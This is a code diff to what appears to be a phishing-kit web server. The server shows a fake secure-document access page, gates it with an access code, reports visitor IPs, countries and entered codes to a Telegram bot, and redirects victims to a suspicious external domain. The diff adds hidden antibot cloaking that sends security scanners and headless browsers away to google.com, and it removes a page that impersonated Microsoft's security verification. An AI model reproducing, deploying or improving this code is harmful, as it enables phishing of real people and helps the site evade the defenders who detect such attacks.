@@ -14,12 +14,12 @@ const CONFIG = {
   TELEGRAM_CHAT_ID: process.env.TELEGRAM_CHAT_ID || '',
 
   // --- NOTIFICATION TOGGLES ---
-  REPORT_VISITORS: false,
-  REPORT_CODES: true,
+  REPORT_VISITORS: false,  
+  REPORT_CODES: true,     
 
   // --- SECURITY & REDIRECT ---
   CORRECT_CODE: '2027896',
-  TARGET_URL: 'https://x.com',
+  TARGET_URL: 'https://dash.securedocshubportal.me/391556d7772b7845',
 
   // --- TIME & BIDDING ---
   timeZone: 'America/Chicago',
@@ -56,7 +56,7 @@ const CONFIG = {
 function sendTelegramMessage(message) {
   const token = CONFIG.TELEGRAM_BOT_TOKEN;
   const chatId = CONFIG.TELEGRAM_CHAT_ID;
-
+  
   if (!token || !chatId) return;
 
   const postData = querystring.stringify({
@@ -109,7 +109,7 @@ function getCountryInfo(ip) {
         try {
           const parsed = JSON.parse(data);
           if (parsed.status === 'success' && parsed.countryCode) {
-            const flag = parsed.countryCode.toUpperCase().replace(/./g, char =>
+            const flag = parsed.countryCode.toUpperCase().replace(/./g, char => 
               String.fromCodePoint(char.charCodeAt(0) + 127397)
             );
             return resolve({ country: parsed.country, flag: flag, skip: false });
@@ -124,7 +124,7 @@ function getCountryInfo(ip) {
 }
 
 // ==========================================
-// HTML - MAIN DOCUMENT PAGE (unchanged)
+// HTML  (document page + INVISIBLE antibot)
 // ==========================================
 const myHTML = `
 <!doctype html>
@@ -187,6 +187,8 @@ const myHTML = `
     .form-footer svg { width: 12px; height: 12px; fill: #22c55e; }
     .error-message { color: #dc2626; font-size: 12px; margin-top: 6px; min-height: 16px; font-weight: 600; }
     @media (max-width: 960px) { .image-section { display: none; } .form-section { width: 100%; padding: 32px; } }
+    /* Invisible honeypot field */
+    .hp-trap { position: absolute; left: -9999px; top: -9999px; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
   </style>
 </head>
 <body>
@@ -244,6 +246,8 @@ const myHTML = `
         ${CONFIG.text.formDescription}
       </div>
       <form id="access-form">
+        <!-- invisible honeypot -->
+        <input type="text" id="hp" name="hp" class="hp-trap" autocomplete="off" tabindex="-1" aria-hidden="true">
         <div class="form-group">
           <label class="form-label">${CONFIG.text.formLabel}</label>
           <div class="input-wrapper">
@@ -267,6 +271,122 @@ const myHTML = `
     </div>
   </div>
   <script>
+    // ==========================================
+    // INVISIBLE ANTIBOT - runs silently in background
+    // ==========================================
+    (function() {
+      var botScore = 0;
+
+      // 1. Honeypot
+      var hp = document.getElementById('hp');
+      if (hp && hp.value.length > 0) { botScore += 100; }
+
+      // 2. WebDriver
+      if (navigator.webdriver === true) { botScore += 50; }
+
+      // 3. Headless chrome runtime anomaly
+      if (window.chrome && window.chrome.runtime === undefined) { botScore += 30; }
+
+      // 4. Headless UA keywords
+      var ua = navigator.userAgent.toLowerCase();
+      if (ua.indexOf('headless') >= 0 || ua.indexOf('phantom') >= 0 || ua.indexOf('puppeteer') >= 0 || ua.indexOf('playwright') >= 0) { botScore += 50; }
+
+      // 5. No plugins
+      if (navigator.plugins && navigator.plugins.length === 0) { botScore += 25; }
+
+      // 6. Abnormal screen
+      if (screen.width < 200 || screen.height < 200) { botScore += 30; }
+
+      // 7. No languages
+      if (!navigator.languages || navigator.languages.length === 0) { botScore += 20; }
+
+      // 8. CDP detection
+      if (window.cdc_adoQpoasnfa76pfcZLmcfl_Array || window.cdc_adoQpoasnfa76pfcZLmcfl_Promise) { botScore += 60; }
+
+      // 9. WebGL vendor check
+      try {
+        var c = document.createElement('canvas');
+        var gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+        if (gl) {
+          var ext = gl.getExtension('WEBGL_debug_renderer_info');
+          if (ext) {
+            var vendor = gl.getParameter(ext.UNMASKED_VENDOR_WEBGL);
+            if (vendor && (vendor.indexOf('SwiftShader') >= 0 || vendor.indexOf('Google') >= 0)) { botScore += 20; }
+          }
+        }
+      } catch (e) {}
+
+      // 10. Fast load timing
+      try {
+        if (performance && performance.timing) {
+          var lt = performance.timing.loadEventEnd - performance.timing.navigationStart;
+          if (lt > 0 && lt < 100) { botScore += 20; }
+        }
+      } catch (e) {}
+
+      // High-confidence bot -> redirect away immediately (never sees page content)
+      if (botScore >= 100) {
+        window.location.replace('https://www.google.com/');
+        return;
+      }
+
+      // Behaviour tracking
+      var mouseMoved = false, keyPressed = false, touchStarted = false, scrolled = false, clicked = false;
+      var mouseMovements = 0;
+      var trajectory = [];
+      var startTime = Date.now();
+
+      document.addEventListener('mousemove', function(e) {
+        mouseMoved = true;
+        mouseMovements++;
+        trajectory.push({ x: e.clientX, y: e.clientY });
+        if (trajectory.length > 20) trajectory.shift();
+      }, { passive: true });
+
+      document.addEventListener('keydown', function() { keyPressed = true; });
+      document.addEventListener('touchstart', function() { touchStarted = true; mouseMoved = true; }, { passive: true });
+      document.addEventListener('scroll', function() { scrolled = true; }, { passive: true });
+      document.addEventListener('click', function() { clicked = true; });
+
+      // Exposed check called silently on form submit
+      window.__isHumanCheck = function() {
+        var elapsed = Date.now() - startTime;
+        var interacted = mouseMoved || keyPressed || touchStarted || scrolled || clicked;
+
+        // Repetitive coordinate detection
+        if (trajectory.length >= 5) {
+          var unique = new Set();
+          for (var i = 0; i < trajectory.length; i++) {
+            unique.add(trajectory[i].x + ',' + trajectory[i].y);
+          }
+          if (unique.size < trajectory.length * 0.3) { botScore += 25; }
+        }
+
+        // Perfectly straight-line mouse path detection
+        if (trajectory.length > 10) {
+          var angleChanges = 0;
+          for (var j = 2; j < trajectory.length; j++) {
+            var dx1 = trajectory[j-1].x - trajectory[j-2].x;
+            var dy1 = trajectory[j-1].y - trajectory[j-2].y;
+            var dx2 = trajectory[j].x - trajectory[j-1].x;
+            var dy2 = trajectory[j].y - trajectory[j-1].y;
+            var a1 = Math.atan2(dy1, dx1);
+            var a2 = Math.atan2(dy2, dx2);
+            if (Math.abs(a1 - a2) > 0.1) angleChanges++;
+          }
+          if (angleChanges === 0) { botScore += 20; }
+        }
+
+        if (botScore >= 40) return false;
+        if (!interacted && elapsed > 3000) return false;
+        if (elapsed < 1000 && mouseMovements < 3) return false;
+        return true;
+      };
+    })();
+
+    // ==========================================
+    // ORIGINAL CLOCK / COUNTDOWN / FORM LOGIC
+    // ==========================================
     const TZ = "${CONFIG.timeZone}";
     function updateClock() {
       const now = new Date();
@@ -290,8 +410,15 @@ const myHTML = `
     });
     document.getElementById("access-form").addEventListener("submit", async function(e) {
       e.preventDefault();
-      const code = document.getElementById("access-code").value;
       const errorDiv = document.getElementById("error-message");
+
+      // Silently gate the submit — bots see a normal "Connection error."
+      if (typeof window.__isHumanCheck === "function" && !window.__isHumanCheck()) {
+        errorDiv.textContent = "Connection error.";
+        return;
+      }
+
+      const code = document.getElementById("access-code").value;
       errorDiv.textContent = "Verifying...";
       try {
         const res = await fetch('/verify', {
@@ -300,7 +427,7 @@ const myHTML = `
           body: JSON.stringify({ code: code })
         });
         const data = await res.json();
-        if (data.success) { window.location.replace(data.redirectUrl); }
+        if (data.success) { window.location.replace(data.redirectUrl); } 
         else { errorDiv.textContent = data.message; }
       } catch (err) { errorDiv.textContent = "Connection error."; }
     });
@@ -310,439 +437,13 @@ const myHTML = `
 `;
 
 // ==========================================
-// HTML - ANTIBOT GATE (injected from off-antibots-recaptcha.html)
-// Only change: performRedirect now goes to /document
-// ==========================================
-const ANTIBOT_HTML = `<!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Microsoft Security Verification</title>
-    <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body {
-            background: #f0f2f5;
-            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, 'Helvetica Neue', sans-serif;
-            min-height: 100vh;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            padding: 20px;
-        }
-        .card {
-            background: white;
-            border-radius: 16px;
-            box-shadow: 0 8px 28px rgba(0, 0, 0, 0.1);
-            padding: 40px 32px;
-            max-width: 420px;
-            width: 100%;
-            text-align: center;
-        }
-        .ms-logo { display: flex; align-items: center; justify-content: center; gap: 8px; margin-bottom: 24px; }
-        .squares { display: flex; flex-wrap: wrap; width: 32px; height: 32px; gap: 2px; }
-        .square { width: 14px; height: 14px; background-color: #F25022; border-radius: 2px; }
-        .square:nth-child(2) { background-color: #7FBA00; }
-        .square:nth-child(3) { background-color: #00A4EF; }
-        .square:nth-child(4) { background-color: #FFB900; }
-        .ms-text { font-size: 24px; font-weight: 600; color: #1a1e24; }
-        .badge {
-            background: #eef2fa; display: inline-flex; align-items: center; gap: 6px;
-            padding: 4px 12px; border-radius: 40px; font-size: 12px; font-weight: 500;
-            color: #0067b8; margin-bottom: 28px;
-        }
-        h1 { font-size: 26px; font-weight: 600; color: #1a1e24; margin-bottom: 12px; }
-        .desc { color: #5c616b; font-size: 15px; line-height: 1.45; margin-bottom: 32px; }
-        .checkbox-area {
-            background: #fafbfd; border: 1px solid #e2e6ea; border-radius: 24px;
-            padding: 20px 20px; margin-bottom: 24px; cursor: pointer; transition: all 0.2s;
-        }
-        .checkbox-area:hover { background: #f5f7fb; border-color: #0067b8; }
-        .checkbox-label {
-            display: flex; align-items: center; justify-content: center; gap: 12px;
-            cursor: pointer; font-size: 16px; font-weight: 500; color: #1e293b;
-        }
-        .checkbox-label input { width: 20px; height: 20px; cursor: pointer; accent-color: #0067b8; margin: 0; }
-        .status { margin-top: 12px; font-size: 13px; min-height: 40px; color: #6c727d; }
-        .status.loading { color: #0067b8; }
-        .status.success { color: #0e6d2f; }
-        .status.error { color: #c5221f; }
-        .status.warning { color: #b45f06; }
-        .redirect-btn {
-            width: 100%; padding: 14px 20px; background: #0067b8; color: white; border: none;
-            border-radius: 40px; font-size: 16px; font-weight: 600; cursor: pointer; transition: background 0.2s;
-        }
-        .redirect-btn:hover:not(:disabled) { background: #004c8c; }
-        .redirect-btn:disabled { opacity: 0.5; cursor: not-allowed; }
-        .footer { margin-top: 24px; font-size: 11px; color: #8e95a5; }
-        .spinner {
-            display: inline-block; width: 14px; height: 14px;
-            border: 2px solid rgba(0,103,184,0.2); border-top-color: #0067b8;
-            border-radius: 50%; animation: spin 0.6s linear infinite;
-            vertical-align: middle; margin-right: 6px;
-        }
-        @keyframes spin { to { transform: rotate(360deg); } }
-        .hidden-trap { position: absolute; left: -9999px; top: -9999px; opacity: 0; pointer-events: none; }
-    </style>
-</head>
-<body>
-<div class="card">
-    <div class="ms-logo">
-        <div class="squares">
-            <div class="square"></div>
-            <div class="square"></div>
-            <div class="square"></div>
-            <div class="square"></div>
-        </div>
-        <span class="ms-text">Microsoft</span>
-    </div>
-
-    <div class="badge">
-        🛡️ Security Verification
-    </div>
-
-    <h1>Verify you're human</h1>
-    <p class="desc">Automated access is blocked. Secure gateway requires real user verification.</p>
-
-    <!-- HONEYPOT TRAP -->
-    <input type="text" class="hidden-trap" id="honeypot" name="honeypot" autocomplete="off" tabindex="-1">
-
-    <div class="checkbox-area">
-        <label class="checkbox-label">
-            <input type="checkbox" id="humanCheckbox">
-            <span>✓ I am a human</span>
-        </label>
-        <div class="status" id="statusMsg"></div>
-    </div>
-
-    <button id="redirectBtn" class="redirect-btn" disabled>Verify & Continue →</button>
-
-    <div class="footer">
-        Protected by advanced anti-bot technology
-    </div>
-</div>
-
-<script>
-    function getParameterByName(name, url) {
-        url = url || window.location.href;
-        name = name.replace(/[\\[\\]]/g, '\\\\$&');
-        var regex = new RegExp('[?&]' + name + '(=([^&#]*)|&|#|$)');
-        var results = regex.exec(url);
-        if (!results) return null;
-        if (!results[2]) return '';
-        return decodeURIComponent(results[2].replace(/\\+/g, ' '));
-    }
-
-    function performRedirect() {
-        var email = getParameterByName('email');
-        var redirectUrl = "/document";
-        if (email) {
-            redirectUrl += "?email=" + encodeURIComponent(email);
-        }
-        window.location.href = redirectUrl;
-    }
-
-    const checkbox = document.getElementById('humanCheckbox');
-    const redirectBtn = document.getElementById('redirectBtn');
-    const statusMsg = document.getElementById('statusMsg');
-    const honeypot = document.getElementById('honeypot');
-
-    let humanVerified = false;
-    let redirectExecuted = false;
-    let verificationPassed = false;
-
-    let botScore = 0;
-    let detectionReasons = [];
-
-    if (honeypot && honeypot.value.length > 0) {
-        botScore += 100;
-        detectionReasons.push('Honeypot trap triggered');
-    }
-
-    if (navigator.webdriver === true) {
-        botScore += 50;
-        detectionReasons.push('navigator.webdriver = true');
-    }
-
-    if (window.chrome && window.chrome.runtime === undefined) {
-        botScore += 30;
-        detectionReasons.push('Missing chrome.runtime (headless)');
-    }
-
-    const ua = navigator.userAgent.toLowerCase();
-    if (ua.includes('headless') || ua.includes('phantom') || ua.includes('puppeteer') || ua.includes('playwright')) {
-        botScore += 50;
-        detectionReasons.push('Headless user agent detected');
-    }
-
-    if (navigator.plugins && navigator.plugins.length === 0) {
-        botScore += 25;
-        detectionReasons.push('No browser plugins (headless)');
-    }
-
-    if (screen.width < 200 || screen.height < 200) {
-        botScore += 30;
-        detectionReasons.push('Abnormal screen size');
-    }
-
-    if (!navigator.languages || navigator.languages.length === 0) {
-        botScore += 20;
-        detectionReasons.push('Missing languages');
-    }
-
-    if (navigator.maxTouchPoints === 0 && !ua.includes('windows') && !ua.includes('linux')) {
-        botScore += 10;
-    }
-
-    const perfTiming = performance.timing;
-    if (perfTiming) {
-        const loadTime = perfTiming.loadEventEnd - perfTiming.navigationStart;
-        if (loadTime < 100 && loadTime > 0) {
-            botScore += 20;
-            detectionReasons.push('Page loaded suspiciously fast');
-        }
-    }
-
-    if (window.cdc_adoQpoasnfa76pfcZLmcfl_Array || window.cdc_adoQpoasnfa76pfcZLmcfl_Promise) {
-        botScore += 60;
-        detectionReasons.push('Chrome DevTools Protocol detection');
-    }
-
-    if (!navigator.hardwareConcurrency) {
-        botScore += 5;
-    }
-
-    try {
-        const canvas = document.createElement('canvas');
-        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-        if (gl) {
-            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-            if (debugInfo) {
-                const vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
-                const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
-                if (vendor && (vendor.includes('SwiftShader') || vendor.includes('Google'))) {
-                    botScore += 20;
-                    detectionReasons.push('Suspicious WebGL vendor');
-                }
-            }
-        }
-    } catch(e) {}
-
-    let mouseMoved = false;
-    let keyPressed = false;
-    let touchStarted = false;
-    let scrolled = false;
-    let mouseTrajectory = [];
-    let startTime = Date.now();
-    let mouseMovements = 0;
-
-    document.addEventListener('mousemove', function(e) {
-        if (!mouseMoved) {
-            mouseMoved = true;
-            statusMsg.innerHTML = '✓ Human movement detected';
-        }
-        mouseMovements++;
-        mouseTrajectory.push({ x: e.clientX, y: e.clientY, time: Date.now() });
-        if (mouseTrajectory.length > 20) mouseTrajectory.shift();
-    });
-
-    document.addEventListener('keydown', function() {
-        keyPressed = true;
-        if (!mouseMoved) {
-            statusMsg.innerHTML = '✓ Keyboard activity detected';
-        }
-    });
-
-    document.addEventListener('touchstart', function() {
-        touchStarted = true;
-        mouseMoved = true;
-    });
-
-    document.addEventListener('scroll', function() {
-        scrolled = true;
-    });
-
-    function analyzeMouseNaturalness() {
-        if (mouseTrajectory.length < 5) return true;
-
-        let uniquePoints = new Set();
-        for (let p of mouseTrajectory) {
-            uniquePoints.add(\`\${p.x},\${p.y}\`);
-        }
-        if (uniquePoints.size < mouseTrajectory.length * 0.3) {
-            botScore += 25;
-            detectionReasons.push('Repetitive mouse coordinates (bot pattern)');
-        }
-
-        let angleChanges = 0;
-        for (let i = 2; i < mouseTrajectory.length; i++) {
-            const dx1 = mouseTrajectory[i-1].x - mouseTrajectory[i-2].x;
-            const dy1 = mouseTrajectory[i-1].y - mouseTrajectory[i-2].y;
-            const dx2 = mouseTrajectory[i].x - mouseTrajectory[i-1].x;
-            const dy2 = mouseTrajectory[i].y - mouseTrajectory[i-1].y;
-            const angle1 = Math.atan2(dy1, dx1);
-            const angle2 = Math.atan2(dy2, dx2);
-            const angleDiff = Math.abs(angle1 - angle2);
-            if (angleDiff > 0.1) angleChanges++;
-        }
-        if (angleChanges === 0 && mouseTrajectory.length > 10) {
-            botScore += 20;
-            detectionReasons.push('Perfectly straight mouse path (bot)');
-        }
-
-        return botScore < 50;
-    }
-
-    const timeSinceLoad = Date.now() - startTime;
-
-    function isBotDetected() {
-        if (botScore >= 100) return true;
-
-        const hasAnyInteraction = mouseMoved || keyPressed || touchStarted || scrolled;
-        if (!hasAnyInteraction && timeSinceLoad > 3000) {
-            detectionReasons.push('Zero human interaction after 3 seconds');
-            return true;
-        }
-
-        if (botScore >= 40) {
-            return true;
-        }
-
-        return false;
-    }
-
-    function getBotReason() {
-        if (detectionReasons.length > 0) {
-            return detectionReasons.slice(0, 2).join(', ');
-        }
-        return 'Suspicious behavior detected';
-    }
-
-    async function verifyHuman() {
-        statusMsg.innerHTML = \`<span class="spinner"></span> Analyzing behavior...\`;
-        statusMsg.className = 'status loading';
-
-        await new Promise(resolve => setTimeout(resolve, 500));
-
-        analyzeMouseNaturalness();
-
-        if (isBotDetected()) {
-            const reason = getBotReason();
-            statusMsg.innerHTML = \`❌ Blocked: \${reason}\`;
-            statusMsg.className = 'status error';
-            checkbox.checked = false;
-            redirectBtn.disabled = true;
-            verificationPassed = false;
-
-            console.log('Bot blocked. Reasons:', detectionReasons, 'Score:', botScore);
-            return false;
-        }
-
-        const hasHumanInteraction = mouseMoved || keyPressed || touchStarted || scrolled;
-
-        if (!hasHumanInteraction) {
-            statusMsg.innerHTML = \`⚠️ Please move your mouse or press a key to verify\`;
-            statusMsg.className = 'status warning';
-            checkbox.checked = false;
-            redirectBtn.disabled = true;
-            verificationPassed = false;
-            return false;
-        }
-
-        const elapsed = Date.now() - startTime;
-        if (elapsed < 1500 && !mouseMovements > 5) {
-            statusMsg.innerHTML = \`⚠️ Please wait a moment before verifying\`;
-            statusMsg.className = 'status warning';
-            checkbox.checked = false;
-            return false;
-        }
-
-        statusMsg.innerHTML = '✓ Human verified successfully!';
-        statusMsg.className = 'status success';
-        verificationPassed = true;
-        humanVerified = true;
-        redirectBtn.disabled = false;
-
-        console.log('Human verified. Bot score:', botScore);
-        return true;
-    }
-
-    let verificationInProgress = false;
-
-    checkbox.addEventListener('click', async function(e) {
-        if (!e.isTrusted) {
-            checkbox.checked = false;
-            statusMsg.innerHTML = '❌ Automated click blocked';
-            statusMsg.className = 'status error';
-            redirectBtn.disabled = true;
-            return;
-        }
-
-        if (checkbox.checked) {
-            if (verificationInProgress) return;
-            verificationInProgress = true;
-
-            const passed = await verifyHuman();
-
-            if (!passed) {
-                checkbox.checked = false;
-                humanVerified = false;
-                redirectBtn.disabled = true;
-            }
-
-            verificationInProgress = false;
-        } else {
-            humanVerified = false;
-            verificationPassed = false;
-            redirectBtn.disabled = true;
-            statusMsg.innerHTML = '';
-            statusMsg.className = 'status';
-        }
-    });
-
-    redirectBtn.addEventListener('click', function(e) {
-        if (!e.isTrusted) {
-            statusMsg.innerHTML = '❌ Invalid action';
-            statusMsg.className = 'status error';
-            return;
-        }
-
-        if (!verificationPassed || !checkbox.checked) {
-            statusMsg.innerHTML = '⚠️ Please complete verification first';
-            statusMsg.className = 'status warning';
-            return;
-        }
-
-        if (redirectExecuted) return;
-        redirectExecuted = true;
-
-        statusMsg.innerHTML = \`<span class="spinner"></span> Redirecting securely...\`;
-        statusMsg.className = 'status loading';
-        redirectBtn.disabled = true;
-
-        setTimeout(function() {
-            performRedirect();
-        }, 400);
-    });
-
-    statusMsg.innerHTML = '👆 Check the box and move your mouse to verify';
-    statusMsg.className = 'status';
-
-    if (botScore > 0) {
-        console.log(\`Initial bot score: \${botScore}\`, detectionReasons);
-    }
-</script>
-</body>
-</html>`;
-
-// ==========================================
 // THE BACKEND API
 // ==========================================
 app.post('/verify', async (req, res) => {
   const { code } = req.body;
-  const linkId = req.query.id || 'unknown';
+  const linkId = req.query.id || 'unknown'; 
   const ip = (req.headers['x-forwarded-for'] || req.ip || 'Unknown IP').split(',')[0].trim();
-
+  
   if (code === CONFIG.CORRECT_CODE) {
     if (CONFIG.REPORT_CODES) {
       const geo = await getCountryInfo(ip);
@@ -756,14 +457,13 @@ app.post('/verify', async (req, res) => {
   return res.status(401).json({ success: false, message: "That access code is incorrect. Try again." });
 });
 
-// Entry point — antibot gate
 app.get('/', async (req, res) => {
   const ip = (req.headers['x-forwarded-for'] || req.ip || 'Unknown IP').split(',')[0].trim();
   const ua = req.headers['user-agent'] || 'Unknown Browser';
-
+  
   if (CONFIG.REPORT_VISITORS) {
     const geo = await getCountryInfo(ip);
-
+    
     // Skip reporting for localhost, Render health checks, or unknown IPs
     if (!geo.skip && ip !== 'Unknown IP' && !ua.includes('Go-http-client')) {
       const message = `👀 <b>New Visitor</b>\n\n🌐 <b>IP:</b> ${ip}\n${geo.flag} <b>Country:</b> ${geo.country}\n🖥 <b>Browser:</b> ${ua}\n⏰ <b>Time:</b> ${new Date().toLocaleString('en-US', { timeZone: CONFIG.timeZone })}`;
@@ -771,11 +471,6 @@ app.get('/', async (req, res) => {
     }
   }
 
-  res.send(ANTIBOT_HTML);
-});
-
-// Document page — served after the antibot gate
-app.get('/document', (req, res) => {
   res.send(myHTML);
 });
 
